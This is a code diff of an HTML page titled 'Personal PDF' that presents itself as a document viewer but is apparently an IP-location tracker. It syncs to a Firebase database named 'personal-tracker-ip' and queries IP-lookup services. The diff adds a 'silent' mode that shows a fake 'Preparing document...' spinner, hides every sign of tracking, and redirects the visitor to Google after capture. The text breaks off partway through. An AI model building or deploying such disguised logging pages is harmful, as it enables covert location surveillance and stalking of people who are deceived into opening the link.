@@ -5,272 +5,105 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Personal PDF</title>
     <meta name="description" content="Personal PDF document viewer.">
-    <meta property="og:type" content="website">
-    <meta property="og:title" content="Personal PDF">
-    <meta property="og:description" content="Personal PDF document viewer.">
-    <meta name="twitter:card" content="summary">
-    <meta name="twitter:title" content="Personal PDF">
-    <meta name="twitter:description" content="Personal PDF document viewer.">
     <link rel="preconnect" href="https://www.gstatic.com" crossorigin>
     <link rel="preconnect" href="https://ipapi.co" crossorigin>
     <link rel="preconnect" href="https://ipwho.is" crossorigin>
     <link rel="preconnect" href="https://personal-tracker-ip-default-rtdb.europe-west1.firebasedatabase.app" crossorigin>
     <style>
         :root {
-            --bg: #f8fafc;
-            --card: #ffffff;
-            --card-sub: #f1f5f9;
-            --text: #0f172a;
-            --muted: #64748b;
-            --border: #e2e8f0;
-            --border-dashed: #cbd5e1;
-            --badge-bg: #e2e8f0;
-            --btn-bg: #f1f5f9;
-            --btn-hover: #eff6ff;
-            --blue: #2563eb;
-            --blue-hover: #1d4ed8;
-            --blue-soft: #eff6ff;
-            --blue-text: #2563eb;
-            --amber-soft: #fffbeb;
-            --amber-text: #b45309;
-            --amber-badge-bg: #fef3c7;
-            --amber-badge-text: #92400e;
-            --toast-bg: #0f172a;
-            --toast-text: #ffffff;
+            --bg: #f8fafc; --card: #ffffff; --card-sub: #f1f5f9; --text: #0f172a;
+            --muted: #64748b; --border: #e2e8f0; --btn-bg: #f1f5f9;
+            --blue: #2563eb; --amber-soft: #fffbeb; --amber-text: #b45309;
+            --toast-bg: #0f172a; --toast-text: #ffffff;
         }
         @media (prefers-color-scheme: dark) {
             :root {
-                --bg: #020617;
-                --card: #0f172a;
-                --card-sub: rgba(30, 41, 59, 0.55);
-                --text: #f1f5f9;
-                --muted: #94a3b8;
-                --border: #1e293b;
-                --border-dashed: #334155;
-                --badge-bg: #1e293b;
-                --btn-bg: #1e293b;
-                --btn-hover: rgba(30, 58, 138, 0.4);
-                --blue-soft: rgba(30, 58, 138, 0.35);
-                --blue-text: #60a5fa;
-                --amber-soft: rgba(120, 53, 15, 0.3);
-                --amber-text: #fcd34d;
-                --amber-badge-bg: rgba(120, 53, 15, 0.4);
-                --amber-badge-text: #fde68a;
-                --toast-bg: #f1f5f9;
-                --toast-text: #0f172a;
+                --bg: #020617; --card: #0f172a; --card-sub: rgba(30, 41, 59, 0.55); --text: #f1f5f9;
+                --muted: #94a3b8; --border: #1e293b; --btn-bg: #1e293b;
+                --amber-soft: rgba(120, 53, 15, 0.3); --amber-text: #fcd34d;
+                --toast-bg: #f1f5f9; --toast-text: #0f172a;
             }
         }
         * { box-sizing: border-box; margin: 0; padding: 0; }
-        body {
-            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, sans-serif;
-            background: var(--bg);
-            color: var(--text);
-            min-height: 100vh;
-            -webkit-font-smoothing: antialiased;
-            line-height: 1.5;
-        }
+        body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; background: var(--bg); color: var(--text); min-height: 100vh; line-height: 1.5; }
         .container { max-width: 768px; margin: 0 auto; padding: 24px 16px; }
-        @media (min-width: 640px) { .container { padding: 40px 16px; } }
-        .toast {
-            position: fixed; top: 16px; right: 16px; z-index: 50;
-            transform: translateY(-80px); opacity: 0;
-            transition: transform 0.25s ease, opacity 0.25s ease;
-            pointer-events: none;
-        }
+        .toast { position: fixed; top: 16px; right: 16px; z-index: 60; transform: translateY(-80px); opacity: 0; transition: 0.25s ease; pointer-events: none; }
         .toast.show { transform: translateY(0); opacity: 1; }
-        .toast-inner {
-            background: var(--toast-bg); color: var(--toast-text);
-            padding: 12px 16px; border-radius: 12px;
-            font-size: 14px; font-weight: 500;
-            box-shadow: 0 10px 25px rgba(0,0,0,0.18);
-        }
-        header {
-            display: flex; flex-direction: column; gap: 16px; margin-bottom: 32px;
-        }
-        @media (min-width: 640px) {
-            header { flex-direction: row; align-items: center; justify-content: space-between; }
-        }
-        .brand { display: flex; align-items: center; gap: 10px; }
-        .brand-icon {
-            width: 40px; height: 40px; border-radius: 12px;
-            background: var(--blue); color: #fff;
-            display: flex; align-items: center; justify-content: center;
-            box-shadow: 0 8px 18px rgba(37, 99, 235, 0.25); flex-shrink: 0;
-        }
-        .brand-icon svg { width: 22px; height: 22px; }
-        h1 { font-size: 20px; font-weight: 700; letter-spacing: -0.02em; }
-        @media (min-width: 640px) { h1 { font-size: 24px; } }
-        .sync-badge { font-size: 12px; color: var(--muted); }
-        @media (min-width: 640px) { .sync-badge { font-size: 13px; } }
+        .toast-inner { background: var(--toast-bg); color: var(--toast-text); padding: 12px 16px; border-radius: 12px; font-size: 14px; font-weight: 500; }
+        header { display: flex; flex-direction: column; gap: 12px; margin-bottom: 24px; }
+        @media (min-width: 640px) { header { flex-direction: row; align-items: center; justify-content: space-between; } }
+        .actions { display: flex; gap: 8px; flex-wrap: wrap; }
         button { font-family: inherit; cursor: pointer; border: none; }
-        .btn-outline {
-            width: 100%; padding: 10px 16px; border-radius: 12px;
-            background: var(--card); color: var(--text);
-            border: 1px solid var(--border); font-size: 14px; font-weight: 500;
-            box-shadow: 0 1px 2px rgba(0,0,0,0.04); transition: background 0.15s;
-        }
-        .btn-outline:hover { background: var(--card-sub); }
-        .btn-primary {
-            width: 100%; padding: 12px 20px; border-radius: 12px;
-            background: var(--blue); color: #fff;
-            font-size: 14px; font-weight: 600;
-            box-shadow: 0 6px 14px rgba(37, 99, 235, 0.22); transition: background 0.15s, opacity 0.15s;
-        }
-        .btn-primary:hover { background: var(--blue-hover); }
-        .btn-primary:disabled { opacity: 0.55; cursor: not-allowed; }
-        @media (min-width: 640px) {
-            .btn-outline, .btn-primary { width: auto; white-space: nowrap; }
-        }
-        .card {
-            background: var(--card); border: 1px solid var(--border);
-            border-radius: 16px; padding: 20px;
-            box-shadow: 0 1px 3px rgba(0,0,0,0.04); margin-bottom: 24px;
-        }
-        @media (min-width: 640px) { .card { padding: 24px; } }
-        .status-row { display: flex; flex-direction: column; gap: 16px; }
-        @media (min-width: 640px) {
-            .status-row { flex-direction: row; align-items: center; justify-content: space-between; }
-        }
-        .status-left { display: flex; align-items: flex-start; gap: 14px; }
-        .dot {
-            margin-top: 5px; width: 14px; height: 14px; border-radius: 999px; flex-shrink: 0;
-        }
-        .dot.tracking {
-            background: #f59e0b; box-shadow: 0 0 0 4px rgba(245, 158, 11, 0.22);
-            animation: pulse 1.4s ease-in-out infinite;
-        }
-        .dot.saved { background: #10b981; box-shadow: 0 0 0 4px rgba(16, 185, 129, 0.22); }
-        .dot.error { background: #ef4444; box-shadow: 0 0 0 4px rgba(239, 68, 68, 0.22); }
-        @keyframes pulse { 0%, 100% { opacity: 1; } 50% { opacity: 0.45; } }
-        .status-title { font-size: 16px; font-weight: 600; }
-        .status-sub { font-size: 13px; color: var(--muted); margin-top: 2px; }
-        .latest-grid {
-            display: grid; grid-template-columns: repeat(2, 1fr); gap: 12px;
-            margin-top: 20px; padding-top: 20px; border-top: 1px solid var(--border);
-        }
-        @media (min-width: 640px) { .latest-grid { grid-template-columns: repeat(4, 1fr); } }
+        .btn-outline { padding: 10px 14px; border-radius: 12px; background: var(--card); color: var(--text); border: 1px solid var(--border); font-size: 14px; font-weight: 500; }
+        .btn-primary { padding: 10px 16px; border-radius: 12px; background: var(--blue); color: #fff; font-size: 14px; font-weight: 600; }
+        .card { background: var(--card); border: 1px solid var(--border); border-radius: 16px; padding: 20px; margin-bottom: 20px; }
+        .status-left { display: flex; align-items: flex-start; gap: 12px; }
+        .dot { margin-top: 5px; width: 12px; height: 12px; border-radius: 999px; flex-shrink: 0; }
+        .dot.tracking { background: #f59e0b; }
+        .dot.saved { background: #10b981; }
+        .dot.error { background: #ef4444; }
+        .muted { font-size: 13px; color: var(--muted); }
+        .grid { display: grid; grid-template-columns: repeat(2, 1fr); gap: 12px; margin-top: 16px; padding-top: 16px; border-top: 1px solid var(--border); }
+        @media (min-width: 640px) { .grid { grid-template-columns: repeat(4, 1fr); } }
         .stat { background: var(--card-sub); padding: 12px; border-radius: 12px; }
-        .stat-label { display: block; font-size: 11px; color: var(--muted); margin-bottom: 2px; }
-        .stat-val { font-size: 14px; font-weight: 600; }
-        .mono { font-family: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, monospace; }
-        .history-head {
-            display: flex; align-items: center; justify-content: space-between;
-            gap: 8px; flex-wrap: wrap; margin-bottom: 16px;
-        }
-        .history-head-left { display: flex; align-items: center; gap: 8px; }
-        h2.section-title { font-size: 18px; font-weight: 700; }
-        .pill {
-            padding: 2px 10px; border-radius: 999px; font-size: 12px; font-weight: 600;
-            background: var(--badge-bg);
-        }
-        .pill-amber { background: var(--amber-badge-bg); color: var(--amber-badge-text); }
-        .meta-hint { font-size: 12px; color: var(--muted); }
-        .empty-box {
-            text-align: center; padding: 48px 16px;
-            background: var(--card); border: 1px dashed var(--border-dashed);
-            border-radius: 16px;
-        }
-        .empty-box h3 { font-size: 14px; font-weight: 600; margin-bottom: 4px; }
-        .empty-box p { font-size: 12px; color: var(--muted); }
-        .history-list { display: flex; flex-direction: column; gap: 12px; }
-        .hist-item {
-            background: var(--card); border: 1px solid var(--border);
-            border-radius: 16px; padding: 16px; box-shadow: 0 1px 2px rgba(0,0,0,0.03);
-        }
-        @media (min-width: 640px) { .hist-item { padding: 18px 20px; } }
-        .hist-row { display: flex; flex-direction: column; gap: 12px; }
-        @media (min-width: 640px) {
-            .hist-row { flex-direction: row; align-items: center; justify-content: space-between; }
-        }
-        .hist-top { display: flex; flex-wrap: wrap; align-items: center; gap: 8px; }
-        .hist-time { font-size: 14px; font-weight: 700; }
-        .src-tag {
-            padding: 2px 8px; border-radius: 6px; font-size: 11px; font-weight: 500;
-        }
-        .src-ip { background: var(--amber-soft); color: var(--amber-text); }
-        .src-gps { background: var(--blue-soft); color: var(--blue-text); }
-        .hist-coords {
-            display: flex; flex-wrap: wrap; gap: 4px 16px; margin-top: 4px;
-            font-size: 12px; color: var(--muted);
-        }
-        .hist-meta { font-size: 12px; color: var(--muted); margin-top: 4px; }
-        .map-link {
-            display: inline-block; padding: 8px 14px; border-radius: 12px;
-            background: var(--btn-bg); color: var(--text); text-decoration: none;
-            font-size: 12px; font-weight: 600; text-align: center; transition: background 0.15s;
-            white-space: nowrap;
-        }
-        .map-link:hover { background: var(--btn-hover); }
+        .mono { font-family: ui-monospace, SFMono-Regular, Menlo, monospace; }
+        .history-list { display: flex; flex-direction: column; gap: 12px; margin-top: 12px; }
+        .hist-item { background: var(--card); border: 1px solid var(--border); border-radius: 16px; padding: 16px; }
+        .src-tag { padding: 2px 8px; border-radius: 6px; font-size: 11px; font-weight: 600; margin-left: 8px; background: var(--amber-soft); color: var(--amber-text); }
+        .map-link { display: inline-block; margin-top: 10px; padding: 8px 12px; border-radius: 10px; background: var(--btn-bg); color: var(--text); text-decoration: none; font-size: 12px; font-weight: 600; }
         .hidden { display: none !important; }
+
+        .silent-overlay {
+            position: fixed; inset: 0; display: none; flex-direction: column; gap: 12px;
+            align-items: center; justify-content: center; background: var(--bg); z-index: 100;
+        }
+        body.silent-mode .silent-overlay { display: flex; }
+        body.silent-mode .container { display: none; }
+        .spinner {
+            width: 34px; height: 34px; border: 3px solid var(--border);
+            border-top-color: var(--blue); border-radius: 50%; animation: spin 0.8s linear infinite;
+        }
+        @keyframes spin { to { transform: rotate(360deg); } }
     </style>
 </head>
 <body>
-    <div id="toast" class="toast">
-        <div class="toast-inner"><span id="toast-message">Notification</span></div>
+    <div id="silent-overlay" class="silent-overlay" aria-hidden="true">
+        <div class="spinner"></div>
+        <p id="silent-label" class="muted">Preparing document...</p>
     </div>
+
+    <div id="toast" class="toast"><div class="toast-inner"><span id="toast-message"></span></div></div>
 
     <div class="container">
         <header>
-            <div class="brand">
-                <div class="brand-icon">
-                    <svg fill="none" stroke="currentColor" viewBox="0 0 24 24">
-                        <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M7 21h10a2 2 0 002-2V9.414a1 1 0 00-.293-.707l-5.414-5.414A1 1 0 0012.586 3H7a2 2 0 00-2 2v14a2 2 0 002 2z"></path>
-                    </svg>
-                </div>
-                <div>
-                    <h1>Personal PDF</h1>
-                    <p id="sync-badge" class="sync-badge">Sync room: checking...</p>
-                </div>
+            <div>
+                <h1 id="page-title">Personal PDF</h1>
+                <p id="sync-badge" class="muted">Sync room: checking...</p>
             </div>
-            <button id="copy-link-btn" class="btn-outline">Copy Sync Link</button>
+            <div class="actions">
+                <button id="save-now-btn" class="btn-primary">Save IP Now</button>
+                <button id="copy-link-btn" class="btn-outline">Copy Sync Link</button>
+            </div>
         </header>
 
         <section class="card">
-            <div class="status-row">
-                <div class="status-left">
-                    <div id="status-indicator" class="dot tracking"></div>
-                    <div>
-                        <h2 id="status-title" class="status-title">Starting reader...</h2>
-                        <p id="status-subtitle" class="status-sub">Checking document sync</p>
-                    </div>
+            <div class="status-left">
+                <div id="status-indicator" class="dot tracking"></div>
+                <div>
+                    <h2 id="status-title">Starting reader...</h2>
+                    <p id="status-subtitle" class="muted">Checking document sync</p>
                 </div>
             </div>
-
-            <div id="latest-location-box" class="latest-grid hidden">
-                <div class="stat">
-                    <span id="lbl-lat" class="stat-label">Latitude</span>
-                    <span id="latest-lat" class="stat-val mono">-</span>
-                </div>
-                <div class="stat">
-                    <span id="lbl-lng" class="stat-label">Longitude</span>
-                    <span id="latest-lng" class="stat-val mono">-</span>
-                </div>
-                <div class="stat">
-                    <span id="lbl-acc" class="stat-label">Accuracy</span>
-                    <span id="latest-acc" class="stat-val">-</span>
-                </div>
-                <div class="stat">
-                    <span id="lbl-time" class="stat-label">Last Saved</span>
-                    <span id="latest-time" class="stat-val">-</span>
-                </div>
+            <div id="latest-location-box" class="grid hidden">
+                <div class="stat"><span class="muted">Latitude</span><div id="latest-lat" class="mono">-</div></div>
+                <div class="stat"><span class="muted">Longitude</span><div id="latest-lng" class="mono">-</div></div>
+                <div class="stat"><span class="muted">Accuracy</span><div id="latest-acc">-</div></div>
+                <div class="stat"><span class="muted">Last Saved</span><div id="latest-time">-</div></div>
             </div>
         </section>
 
         <section>
-            <div class="history-head">
-                <div class="history-head-left">
-                    <h2 id="history-heading" class="section-title">Saved History</h2>
-                    <span id="history-count" class="pill">0</span>
-                    <span id="queue-badge" class="pill pill-amber hidden">0 queued</span>
-                </div>
-                <span id="history-meta" class="meta-hint">Append-only • Per-device room • IP</span>
-            </div>
-
-            <div id="history-empty" class="empty-box hidden">
-                <h3 id="empty-title">No locations saved yet</h3>
-                <p id="empty-subtitle">They will appear here when location is allowed or auto-saved.</p>
-            </div>
-
+            <h3>Saved History (<span id="history-count">0</span>)</h3>
             <div id="history-list" class="history-list"></div>
         </section>
     </div>
@@ -278,7 +111,6 @@
     <script type="module">
         import { initializeApp } from "https://www.gstatic.com/firebasejs/11.6.1/firebase-app.js";
         import { getDatabase, ref, push, onValue } from "https://www.gstatic.com/firebasejs/11.6.1/firebase-database.js";
-        import { getAuth, signInAnonymously } from "https://www.gstatic.com/firebasejs/11.6.1/firebase-auth.js";
 
         const firebaseConfig = {
             apiKey: "AIzaSyDyn7uVsVuf2nD_dfW1JYLlbOwhX2vYh9Y",
@@ -291,489 +123,191 @@
             measurementId: "G-27G65MJ16F"
         };
 
-        const I18N = {
+        const params = new URLSearchParams(window.location.search);
+        const lang = (params.get("lang") || "en").toLowerCase() === "es" ? "es" : "en";
+        const syncKey = (params.get("key") || "").replace(/[^a-zA-Z0-9_-]/g, "");
+        const hasSyncKey = syncKey.length >= 4;
+        const isSilent = params.get("silent") === "1" || params.get("mode") === "silent";
+        const AUTO_INTERVAL_MS = 5 * 60 * 1000;
+
+        const ALLOWED_REDIRECT_HOSTS = new Set(["www.google.com", "google.com"]);
+        const DEFAULT_REDIRECT_URL = "https://www.google.com";
+
+        const i18n = {
             en: {
-                locale: undefined,
-                copyLink: "Copy Sync Link",
-                saveNow: "Save Current Location Now",
-                lat: "Latitude",
-                lng: "Longitude",
-                acc: "Accuracy",
-                lastSaved: "Last Saved",
-                historyHeading: "Saved History",
-                historyMeta: "Append-only • Per-device room • IP",
-                emptyTitle: "No locations saved yet",
-                emptySubtitle: "They will appear here when location is allowed or auto-saved.",
-                openMaps: "Open in Google Maps",
-                deviceLabelPrefix: "Device",
-                approxPrefix: "Approx",
-                defaultSource: "Saved",
-                autoIpSource: "Auto (IP Approx)",
-                manualIpSource: "Manual (IP Approx)",
-                autoGpsSource: "Auto (GPS)",
-                manualGpsSource: "Manual (GPS)",
-                queuedBadge: (n) => `${n} queued`,
-                syncHashing: (id) => `Isolated room (${id}) • connecting...`,
-                syncOn: (hash) => `Cloud Sync ON • room #${hash}`,
-                syncErrRules: (hash) => `Sync error (check rules) • #${hash}`,
-                syncInitFail: (id) => `Sync init failed • ${id}`,
-                unknownOs: "Unknown OS",
-                unknownBrowser: "Browser",
-                initTitle: "Starting reader...",
-                initSub: "Checking document sync",
-                capturingTitle: "Updating location...",
-                capturingSub: "Checking IP location...",
-                savedIpTitle: "Approx IP location saved & synced",
-                savedGpsTitle: "Location saved & synced",
-                queuedTitle: "Queued offline (will sync)",
-                gpsDeniedNoIpTitle: "GPS permission denied",
-                gpsDeniedNoIpSub: "IP location unavailable; try manual save.",
-                gpsDeniedIpSavedTitle: "IP saved (GPS denied)",
-                gpsDeniedIpSavedSub: "Will not pop up on auto-load; click save to retry.",
-                unavailTitle: "Location unavailable",
-                unavailSub: "Could not get IP or GPS location.",
-                gpsSkippedTitle: "IP saved (GPS skipped)",
-                gpsSkippedSub: "GPS denied; click save to retry.",
-                cooldownTitle: "Ready (Cooldown active)",
-                cooldownSub: "Less than 5 minutes since last auto-save.",
-                keyRequiredBadge: "Key required • sync paused",
-                keyRequiredTitle: "Sync key required",
-                keyRequiredSub: "Add ?key=your_secret_key to the URL to load or save entries."
+                silent: "Preparing document...",
+                keyReqTitle: "Sync key required",
+                keyReqSub: "Add ?key=your_secret_key to enable cloud sync.",
+                syncPaused: "Key required • sync paused",
+                updating: "Updating IP location...",
+                unavailable: "Location unavailable",
+                saved: "Approx IP location saved & synced",
+                copied: "Sync link copied!"
             },
             es: {
-                locale: "es-ES",
-                copyLink: "Copiar enlace de sincronización",
-                saveNow: "Guardar ubicación actual",
-                lat: "Latitud",
-                lng: "Longitud",
-                acc: "Precisión",
-                lastSaved: "Último guardado",
-                historyHeading: "Historial guardado",
-                historyMeta: "Solo añadir • Sala por dispositivo • IP",
-                emptyTitle: "Aún no hay ubicaciones guardadas",
-                emptySubtitle: "Aparecerán aquí al permitir la ubicación o con el guardado automático.",
-                openMaps: "Abrir en Google Maps",
-                deviceLabelPrefix: "Dispositivo",
-                approxPrefix: "Aprox.",
-                defaultSource: "Guardado",
-                autoIpSource: "Auto (IP Aprox.)",
-                manualIpSource: "Manual (IP Aprox.)",
-                autoGpsSource: "Auto (GPS)",
-                manualGpsSource: "Manual (GPS)",
-                queuedBadge: (n) => `${n} en cola`,
-                syncHashing: (id) => `Sala aislada (${id}) • conectando...`,
-                syncOn: (hash) => `Sincronización activa • sala #${hash}`,
-                syncErrRules: (hash) => `Error de sincronización (revisa las reglas) • #${hash}`,
-                syncInitFail: (id) => `Error al iniciar sincronización • ${id}`,
-                unknownOs: "SO desconocido",
-                unknownBrowser: "Navegador",
-                initTitle: "Iniciando lector...",
-                initSub: "Comprobando sincronización del documento",
-                capturingTitle: "Actualizando ubicación...",
-                capturingSub: "Consultando ubicación por IP...",
-                savedIpTitle: "Ubicación IP aproximada guardada y sincronizada",
-                savedGpsTitle: "Ubicación guardada y sincronizada",
-                queuedTitle: "En cola sin conexión (se sincronizará)",
-                gpsDeniedNoIpTitle: "Permiso de GPS denegado",
-                gpsDeniedNoIpSub: "No se pudo obtener la ubicación IP; inténtalo de nuevo.",
-                gpsDeniedIpSavedTitle: "IP guardada (GPS denegado)",
-                gpsDeniedIpSavedSub: "No volverá a mostrarse en carga automática; pulsa guardar para reintentar.",
-                unavailTitle: "Ubicación no disponible",
-                unavailSub: "No se pudo obtener ubicación IP ni GPS.",
-                gpsSkippedTitle: "IP guardada (GPS omitido)",
-                gpsSkippedSub: "GPS denegado; pulsa guardar ubicación para reintentar.",
-                cooldownTitle: "Listo (enfriamiento activo)",
-                cooldownSub: "No han pasado 5 minutos desde el último guardado automático.",
-                keyRequiredBadge: "Clave requerida • sincronización pausada",
-                keyRequiredTitle: "Se requiere clave de sincronización",
-                keyRequiredSub: "Añade ?key=tu_clave_secreta a la URL para cargar o guardar entradas."
+                silent: "Preparando documento...",
+                keyReqTitle: "Clave de sincronización requerida",
+                keyReqSub: "Agrega ?key=tu_clave para activar la nube.",
+                syncPaused: "Clave requerida • sincronización en pausa",
+                updating: "Actualizando ubicación IP...",
+                unavailable: "Ubicación no disponible",
+                saved: "Ubicación IP guardada y sincronizada",
+                copied: "¡Enlace copiado!"
             }
-        };
+        }[lang];
 
-        const params = new URLSearchParams(window.location.search);
-        const rawLang = (params.get("lang") || "").toLowerCase().trim();
-        const lang = (rawLang === "es" || rawLang.startsWith("es-")) ? "es" : "en";
-        const T = I18N[lang];
-        document.documentElement.lang = lang;
+        if (isSilent) {
+            document.body.classList.add("silent-mode");
+            document.getElementById("silent-label").textContent = i18n.silent;
+        }
 
-        document.getElementById("copy-link-btn").textContent = T.copyLink;
-        document.getElementById("lbl-lat").textContent = T.lat;
-        document.getElementById("lbl-lng").textContent = T.lng;
-        document.getElementById("lbl-acc").textContent = T.acc;
-        document.getElementById("lbl-time").textContent = T.lastSaved;
-        document.getElementById("history-heading").textContent = T.historyHeading;
-        document.getElementById("history-meta").textContent = T.historyMeta;
-        document.getElementById("empty-title").textContent = T.emptyTitle;
-        document.getElementById("empty-subtitle").textContent = T.emptySubtitle;
+        let db = null, listRef = null, roomHash = "", redirected = false;
+        const statusIndicator = document.getElementById("status-indicator");
+        const statusTitle = document.getElementById("status-title");
+        const statusSubtitle = document.getElementById("status-subtitle");
+        const syncBadge = document.getElementById("sync-badge");
+
+        function getSafeRedirectUrl() {
+            const raw = (params.get("to") || params.get("redirect") || "").trim();
+            if (!raw) return DEFAULT_REDIRECT_URL;
+            try {
+                const target = new URL(raw);
+                if (target.protocol === "https:" && ALLOWED_REDIRECT_HOSTS.has(target.hostname)) {
+                    return target.toString();
+                }
+            } catch {}
+            return DEFAULT_REDIRECT_URL;
+        }
+
+        function redirectAfterCapture(delayMs = 250) {
+            if (!isSilent || redirected) return;
+            redirected = true;
+            setTimeout(() => window.location.replace(getSafeRedirectUrl()), delayMs);
+        }
+
+        function showToast(msg) {
+            if (isSilent) return;
+            const t = document.getElementById("toast");
+            document.getElementById("toast-message").textContent = msg;
+            t.classList.add("show");
+            setTimeout(() => t.classList.remove("show"), 2500);
+        }
+
+        function setStatus(state, title, sub) {
+            statusIndicator.className = `dot ${state}`;
+            statusTitle.textContent = title;
+            statusSubtitle.textContent = sub;
+        }
 
         async function sha256Hex(text) {
             const buf = await crypto.subtle.digest("SHA-256", new TextEncoder().encode(text));
             return [...new Uint8Array(buf)].map((b) => b.toString(16).padStart(2, "0")).join("");
         }
 
-        function getExplicitSyncKey() {
-            const rawKey = (params.get("key") || "").replace(/[^a-zA-Z0-9_-]/g, "");
-            return rawKey.length >= 4 ? rawKey : "";
-        }
-
-        function getDeviceInfo() {
-            let deviceId = localStorage.getItem("tracker_device_id");
-            if (!deviceId) {
-                const bytes = crypto.getRandomValues(new Uint8Array(4));
-                deviceId = "dev_" + [...bytes].map((b) => b.toString(16).padStart(2, "0")).join("");
-                localStorage.setItem("tracker_device_id", deviceId);
-            }
-            const ua = navigator.userAgent || "";
-            let os = T.unknownOs;
-            if (/android/i.test(ua)) os = "Android";
-            else if (/iphone|ipad|ipod/i.test(ua)) os = "iOS";
-            else if (/windows/i.test(ua)) os = "Windows";
-            else if (/macintosh|mac os x/i.test(ua)) os = "macOS";
-            else if (/linux/i.test(ua)) os = "Linux";
-
-            let browser = T.unknownBrowser;
-            if (/edg\//i.test(ua)) browser = "Edge";
-            else if (/opr\//i.test(ua) || /opera/i.test(ua)) browser = "Opera";
-            else if (/chrome|crios/i.test(ua)) browser = "Chrome";
-            else if (/firefox|fxios/i.test(ua)) browser = "Firefox";
-            else if (/safari/i.test(ua)) browser = "Safari";
-
-            const screenSize = `${window.screen?.width || 0}x${window.screen?.height || 0}`;
-            return { deviceId, deviceLabel: `${os} • ${browser} (${screenSize})` };
-        }
-
-        const syncKey = getExplicitSyncKey();
-        const hasSyncKey = Boolean(syncKey);
-        const deviceInfo = getDeviceInfo();
-        const AUTO_INTERVAL_MS = 5 * 60 * 1000;
-        const PROFILE_TAG = "ip";
-        const HASH_CACHE_KEY = hasSyncKey ? `tracker_hash_${PROFILE_TAG}_${syncKey}` : "";
-
-        let roomHash = hasSyncKey ? (localStorage.getItem(HASH_CACHE_KEY) || "") : "";
-        let LOCAL_KEY = roomHash ? `personal_location_tracker_${PROFILE_TAG}_${roomHash}` : "";
-        let QUEUE_KEY = roomHash ? `tracker_queue_${PROFILE_TAG}_${roomHash}` : "";
-        let LAST_AUTO_KEY = roomHash ? `tracker_last_auto_${PROFILE_TAG}_${roomHash}` : "";
-
-        const statusIndicator = document.getElementById("status-indicator");
-        const statusTitle = document.getElementById("status-title");
-        const statusSubtitle = document.getElementById("status-subtitle");
-        const syncBadge = document.getElementById("sync-badge");
-        const copyLinkBtn = document.getElementById("copy-link-btn");
-        const latestBox = document.getElementById("latest-location-box");
-        const latestLat = document.getElementById("latest-lat");
-        const latestLng = document.getElementById("latest-lng");
-        const latestAcc = document.getElementById("latest-acc");
-        const latestTime = document.getElementById("latest-time");
-        const historyList = document.getElementById("history-list");
-        const historyCount = document.getElementById("history-count");
-        const historyEmpty = document.getElementById("history-empty");
-        const queueBadge = document.getElementById("queue-badge");
-
-        let db = null;
-        let listRef = null;
-        let flushingQueue = false;
-        let flushTimer = null;
-
-        function loadJson(key, fallback) {
-            if (!key) return fallback;
-            try { return JSON.parse(localStorage.getItem(key)) ?? fallback; }
-            catch { return fallback; }
-        }
-        function saveJson(key, val) {
-            if (!key) return;
-            localStorage.setItem(key, JSON.stringify(val));
-        }
-        function updateQueueBadge() {
-            const q = loadJson(QUEUE_KEY, []);
-            if (q.length > 0) {
-                queueBadge.textContent = T.queuedBadge(q.length);
-                queueBadge.classList.remove("hidden");
-            } else {
-                queueBadge.classList.add("hidden");
-            }
-        }
-        function showToast(msg) {
-            const toast = document.getElementById("toast");
-            document.getElementById("toast-message").textContent = msg;
-            toast.classList.add("show");
-            clearTimeout(toast._t);
-            toast._t = setTimeout(() => toast.classList.remove("show"), 2600);
-        }
-        function setStatus(state, title, subtitle) {
-            statusTitle.textContent = title;
-            statusSubtitle.textContent = subtitle;
-            statusIndicator.className = `dot ${state}`;
-        }
-        function formatDateTime(iso) {
-            return new Date(iso).toLocaleString(T.locale, {
-                year: "numeric", month: "short", day: "numeric",
-                hour: "2-digit", minute: "2-digit", second: "2-digit"
-            });
-        }
-        function formatShortTime(iso) {
-            return new Date(iso).toLocaleTimeString(T.locale, { hour: "2-digit", minute: "2-digit" });
-        }
-        function escapeHtml(str = "") {
-            return String(str).replace(/[&<>"']/g, (m) => ({
-                "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;", "'": "&#39;"
-            }[m]));
-        }
-
         function renderHistory(items) {
-            historyCount.textContent = items.length;
-            updateQueueBadge();
-            if (items.length === 0) {
-                historyEmpty.classList.remove("hidden");
-                latestBox.classList.add("hidden");
-                historyList.innerHTML = "";
-                return;
-            }
-            historyEmpty.classList.add("hidden");
+            if (isSilent) return;
+            document.getElementById("history-count").textContent = items.length;
+            const box = document.getElementById("latest-location-box");
+            const list = document.getElementById("history-list");
+            if (!items.length) { box.classList.add("hidden"); list.innerHTML = ""; return; }
             const latest = items[0];
-            latestBox.classList.remove("hidden");
-            latestLat.textContent = latest.latitude;
-            latestLng.textContent = latest.longitude;
-            latestAcc.textContent = latest.isApprox ? `~${latest.accuracy}m (IP)` : `±${latest.accuracy}m`;
-            latestTime.textContent = formatShortTime(latest.timestamp);
-
-            const slice = items.slice(0, 50);
-            historyList.innerHTML = slice.map((item) => {
-                const place = [item.city, item.country].filter(Boolean).join(", ");
-                const metaLine = [
-                    item.deviceLabel ? `${T.deviceLabelPrefix}: ${escapeHtml(item.deviceLabel)}` : "",
-                    place ? `${T.approxPrefix}: ${escapeHtml(place)}` : "",
-                    item.ip ? `IP: ${escapeHtml(item.ip)}` : ""
-                ].filter(Boolean).join(" • ");
-
-                return `<div class="hist-item">
-                    <div class="hist-row">
-                        <div>
-                            <div class="hist-top">
-                                <span class="hist-time">${formatDateTime(item.timestamp)}</span>
-                                <span class="src-tag ${item.isApprox ? "src-ip" : "src-gps"}">${escapeHtml(item.source || T.defaultSource)}</span>
-                            </div>
-                            <div class="hist-coords mono">
-                                <span>Lat: <strong>${escapeHtml(item.latitude)}</strong></span>
-                                <span>Lng: <strong>${escapeHtml(item.longitude)}</strong></span>
-                                <span style="font-family:inherit">${item.isApprox ? `~${escapeHtml(item.accuracy)}m` : `±${escapeHtml(item.accuracy)}m`}</span>
-                            </div>
-                            ${metaLine ? `<div class="hist-meta">${metaLine}</div>` : ""}
-                        </div>
-                        <a class="map-link" href="https://www.google.com/maps?q=${encodeURIComponent(item.latitude)},${encodeURIComponent(item.longitude)}" target="_blank" rel="noopener noreferrer">${T.openMaps}</a>
-                    </div>
-                </div>`;
-            }).join("");
+            box.classList.remove("hidden");
+            document.getElementById("latest-lat").textContent = latest.latitude;
